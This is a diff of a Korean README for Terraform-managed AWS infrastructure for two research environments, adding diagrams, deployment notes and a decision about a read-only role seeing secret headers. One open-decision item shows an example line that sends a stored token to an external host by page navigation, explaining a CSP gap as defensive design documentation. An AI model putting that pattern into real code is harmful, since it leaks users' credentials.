@@ -4,9 +4,29 @@ AWS 인프라입니다. 설계는 `server/docs/SPEC.md` 3.2(배포 방식)와 4�
 
 **상태:** 코드만 있고 아직 AWS에 만든 적이 없습니다(`plan`·`apply` 전). `terraform validate`와 함수 테스트만 확인했습니다.
 
+## 구성도
+
+SPEC 4.1의 구성을 이 폴더의 코드 기준으로 그린 것입니다. 코드를 바꾸면 그림도 함께 고칩니다. `pilot`과 `study`는 가운데 "환경 한 벌" 구성을 각각 한 벌씩 가집니다(서울 리전 `ap-northeast-2`, 이름은 `cowrite-<env>-…`).
+
+![CoWrite AWS 구성: CloudFront, 내부 ALB, Fargate와 데이터 저장소, 배포 경로](docs/cowrite-aws-architecture.drawio.svg)
+
+그림 파일 `docs/cowrite-aws-architecture.drawio.svg`는 draw.io로 열어 바로 고칠 수 있습니다(다이어그램 원본이 파일 안에 들어 있음). 고친 뒤에는 `drawio -x -f svg -e -b 10 -o docs/cowrite-aws-architecture.drawio.svg docs/cowrite-aws-architecture.drawio.svg`처럼 같은 이름으로 다시 내보냅니다.
+
+### 요청 흐름
+
+- 서버는 NAT 없이 공인 IP로 AWS 서비스를 호출합니다. 들어오는 요청은 ALB에서 온 8000번만 허용합니다.
+- 비밀 헤더 값은 Terraform이 만들어 CloudFront origin 설정과 Secrets Manager에 같은 값으로 넣습니다.
+- 사이트 버킷은 공개하지 않고, 이 환경의 CloudFront만 OAC로 읽습니다.
+
+### 환경과 배포 경로
+
+- 인프라를 만들고 바꾸는 것(`apply`)은 팀장 PC에서만 합니다. GitHub Actions는 만들어진 인프라 위에 서버 이미지와 변형 화면을 올리고, plan만 봅니다.
+- 정상 배포의 새 태스크 정의는 GitHub Actions가 등록하고, Terraform은 서비스가 어느 태스크 정의를 쓰는지만 무시합니다(`aws_ecs_service.api`의 `ignore_changes = [task_definition]`). 처음 태스크 정의(`aws_ecs_task_definition.bootstrap`) 자체는 계속 Terraform이 관리하므로, `bootstrap_image` 같은 입력을 바꾸면 apply가 새 리비전을 만듭니다. 다만 서비스는 그 리비전으로 바뀌지 않습니다.
+- 두 환경은 같은 조건으로 같은 GitHub 이벤트를 받습니다. 어떤 이벤트가 어느 환경에 배포할지는 배포 워크플로를 만들 때 정합니다(아래 결정 7). 팀원별 변형 배포 역할은 아직 없습니다.
+
 ## 환경 두 개
 
-같은 코드(`modules/cowrite-env`)로 서로 완전히 분리된 환경 두 벌을 만듭니다. 테이블, 버킷, 서버, CloudFront 주소, 권한이 모두 따로입니다. 두 기간이 겹칠 수 있어서, 파일럿에서 무엇을 바꿔도 본 연구 환경은 바뀌지 않게 하려는 구조입니다.
+같은 코드(`modules/cowrite-env`)로 서로 분리된 환경 두 벌을 만듭니다. 테이블, 버킷, 서버, CloudFront 주소, 비밀 헤더, 역할이 모두 따로입니다. 예외: 각 환경의 `infra-plan` 역할은 관리형 ReadOnly라서 계정 전체 리소스의 설정(두 환경 모두)을 볼 수 있습니다. 연구 데이터(모든 환경의 데이터 버킷 객체와 DynamoDB 항목) 읽기는 막혀 있고, S3 객체는 자기 환경 state 파일만 읽을 수 있습니다(다른 객체 읽기는 명시적 Deny). 다만 다른 환경의 비밀 헤더 값은 CloudFront·ALB 설정 조회로 여전히 보입니다(아래 결정 8). 두 기간이 겹칠 수 있어서, 파일럿에서 무엇을 바꿔도 본 연구 환경은 바뀌지 않게 하려는 구조입니다.
 
 | 환경 | 폴더 | 쓰는 사람 | 이름 예 |
 |---|---|---|---|
@@ -49,11 +69,12 @@ SPEC대로 두고 코드는 바꾸지 않았습니다. 정하면 SPEC과 코드�
 5. **CSP가 막는 범위가 SPEC 4.3의 설명보다 좁습니다.** CSP(`connect-src`, `img-src`, `form-action`)는 fetch·이미지·폼 전송은 막지만 **페이지 이동**은 막지 못합니다. 변형 코드가 `location.href = "https://외부/?t=" + 토큰`처럼 이동하면 브라우저에 저장된 토큰이 외부로 나갈 수 있습니다. 코드는 SPEC의 CSP 문자열 그대로이고, 브라우저 설정만으로는 이동을 막을 방법이 없습니다. 파일럿은 팀원끼리라 감수할 수도 있지만, **본 연구 환경은 참여자 토큰이 걸려 있어 참여자를 받기 전에 정해야 합니다.** 방법: (가) 본 연구 환경에는 팀장이 리뷰한 최종 에디터만 올리고(변형 push 배포 없음) 위험을 문서로 남기기, (나) 토큰을 변형 코드가 읽지 못하는 구조로 바꾸기(예: 별도 origin의 인증 페이지 + 변형은 sandbox iframe, SDK 구조가 바뀌는 큰 일).
 6. **월 예산 100달러는 두 환경을 합친 금액입니다.** 환경 하나가 월 약 40달러라, 둘 다 켜 두면 기본 비용만 약 80달러여서 50%·80% 알림이 매달 울릴 수 있습니다. 금액을 올릴지, 그대로 둘지 정합니다(`account/budget.tf`).
 7. **어떤 GitHub 이벤트가 어느 환경에 배포할지:** 지금 두 환경의 팀장 역할은 같은 조건(SPEC 4.6: `main` push 등)입니다. 본 연구 환경은 수동 배포(`workflow_dispatch`)로만 바꾸는 식으로, 배포 워크플로(10장 P3)를 만들 때 정합니다.
+8. **`infra-plan` 역할이 다른 환경의 비밀 헤더 값을 볼 수 있습니다.** SPEC 4.6대로 관리형 ReadOnly를 붙였기 때문에, 한 환경의 `infra-plan` 자격 증명으로 다른 환경의 CloudFront 설정(`GetDistributionConfig`, origin 사용자 지정 헤더 값 포함)과 ALB 규칙(`DescribeRules`)을 조회할 수 있습니다. state 파일 경로는 S3 Deny로 막았지만 이 조회 경로는 남습니다. 이 역할은 팀장이 시작한 PR 실행만 받을 수 있고, 비밀 헤더만으로는 사용자 토큰 검사를 넘지 못해서 위험은 작습니다. 방법: (가) 이대로 두기, (나) ReadOnly를 plan에 필요한 조회만 담은 정책으로 바꾸고 다른 배포의 CloudFront 조회를 Deny(ALB `Describe*`는 리소스 단위로 막을 수 없어 완전히 막으려면 계정 분리 필요). 이 역할은 `infra-ci.yml`(10장 P3)이 생길 때 쓰이므로 그때 결정 1과 함께 정합니다.
 
 ## 처음 만들기 (I0, 팀장 PC)
 
 1. **(apply 전)** GitHub 저장소의 OIDC `sub` 형식을 바꾸고(`include_claim_keys = ["repo", "context", "event_name", "actor"]`), 임시 워크플로로 실제 `sub`를 확인합니다(4.6). 확인한 불변 ID를 `envs/<env>/main.tf`의 `github_owner_id`·`github_repo_id`에 넣습니다.
-2. state 버킷을 손으로 만듭니다(서울 리전, 버전 관리·암호화 켜고 공개 차단). 비밀 헤더 값이 state에 남으므로 접근을 팀장만으로 제한합니다.
+2. state 버킷을 손으로 만듭니다(서울 리전, 버전 관리·암호화 켜고 공개 차단). 비밀 헤더 값이 state에 남으므로 접근을 팀장과 각 환경의 `infra-plan` 역할(자기 환경 state만 읽기)로 제한합니다.
 3. 버킷 이름을 `backend.hcl`의 `bucket`과 `envs/<env>/main.tf`의 `state_bucket_name`에 넣고 PR로 올립니다. 비어 있으면 plan이 멈춥니다.
 4. 계정 공용 리소스(한 번만):
 
